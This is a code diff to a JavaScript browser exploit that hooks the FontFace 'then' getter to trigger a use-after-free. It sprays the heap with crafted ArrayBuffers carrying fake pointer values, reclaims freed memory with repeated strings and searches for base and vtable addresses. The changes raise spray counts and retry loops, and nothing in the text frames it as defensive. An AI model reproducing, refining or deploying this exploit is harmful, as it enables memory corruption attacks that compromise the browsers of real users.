@@ -69,8 +69,9 @@ function plog(tag, detail){ try{ var m=document.getElementById("msg"); var p=__P
 function hx(u8,off,n){ var s=""; for(var i=0;i<n&&off+i<u8.length;i++){ var b=u8[off+i]; s+=(b<16?"0":"")+b.toString(16); } return s; }
 var ctx=null, armed=false, pool=[], fam="", fired=0, mode=0, craftT=0n, craftCap=1;
 var srcView=null;
+var swarmMax=0;
 function swarm(){
-  for(var s=11;s<=15;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=mode===2?4:(s===15?48:16); for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
+  for(var s=11;s<=15;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=swarmMax>0?swarmMax:(s===15?128:64); for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
 }
 function installThen(proto){ Object.defineProperty(proto,"then",{configurable:true,get:function(){ fired++; if(!armed) return undefined; armed=false; try{swarm();}catch(e){plog("X1408S-SWARM-ERR",String(e));} return undefined; }}); }
 installThen(FontFace.prototype);
@@ -115,11 +116,12 @@ function run(){
     var ctx1=ctx, fam1=fam;
     plog("X1408S-HIT","n="+hit.n+" poolLen="+pool.length);
     try{ var w0=ctx1.measureText("\u03A9").width; plog("X1408S-WARM","w="+w0); }catch(e){ plog("X1408S-WARMERR",String(e)); }
-    craftT=B; craftCap=2; mode=2;
+    craftT=B; craftCap=2; mode=2; newFamilyIn(iw,idoc,"S2");
+    pool=[];
     plog("X1408S-FREED","h0="+hx(u8,0,24));
     function checkB(){ var len=dv.getUint32(4,true), ptr=dv.getBigUint64(8,true); return (len>=800 && len<=900 && ptr===B+20n && u8[20]===0x42); }
     var owner=null, ownerName="", ownerLen=0;
-    for(var rep=0; rep<32 && !owner; rep++){
+    for(var rep=0; rep<128 && !owner; rep++){
       var s="B".repeat(L);
       if(checkB()){ owner=s; ownerName="REPEAT"; ownerLen=dv.getUint32(4,true); break; }
       s=null;
@@ -127,13 +129,6 @@ function run(){
     if(!owner){
       var en="B".padEnd(L,"B");
       if(checkB()){ owner=en; ownerName="PADEND"; ownerLen=dv.getUint32(4,true); }
-    }
-    if(!owner){
-      for(var rep2=0; rep2<8 && !owner; rep2++){
-        var s2="C".repeat(848);
-        if(checkB()){ owner=s2; ownerName="REPEAT2"; ownerLen=dv.getUint32(4,true); break; }
-        s2=null;
-      }
     }
     if(!owner){ plog("X1408S-MISS","last="+hx(u8,0,48)); return; }
     _hk("[6] string reclaim ok name="+ownerName);
@@ -262,6 +257,7 @@ function run(){
     plog("X1408S-PRE","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16)+" base=0x"+bse.toString(16)+" T=0x"+T.toString(16)+" nCands="+cands.length);
     var kp=0; var hitMark=false;
     pool=[];
+    swarmMax=4;
     var vtCtx=idoc.createElement("canvas").getContext("2d");
     for(var fi=0; fi<cands.length; fi++){
       _hk("[7+"+fi+"] trying cand "+fi+"/"+cands.length);
